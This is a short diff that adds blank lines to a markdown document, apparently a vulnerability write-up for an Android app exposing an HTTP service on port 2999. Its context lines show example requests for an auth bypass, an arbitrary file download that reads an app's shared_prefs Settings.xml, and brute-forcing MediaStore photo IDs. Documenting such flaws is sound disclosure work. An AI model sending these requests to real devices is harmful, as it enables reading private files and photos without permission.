@@ -48,6 +48,7 @@ done
 ## HTTP Examples
 
 **Auth bypass:**
+
 ```http
 GET /DontExist HTTP/1.1
 Host: 192.168.x.x:2999
@@ -57,6 +58,7 @@ Content-Length: 0
 ```
 
 **Arbitrary file download:**
+
 ```http
 GET /download?metadatatype=file&metadataid=%2Fdata%2Fdata%2F<app.package.name>%2Fshared_prefs%2FSettings.xml&filetype=raw HTTP/1.1
 
@@ -66,6 +68,7 @@ HTTP/1.1 200 OK
 ```
 
 **MediaStore ID brute-force:**
+
 ```http
 GET /download?metadatatype=photo&metadataid=42&filetype=raw HTTP/1.1
 ```
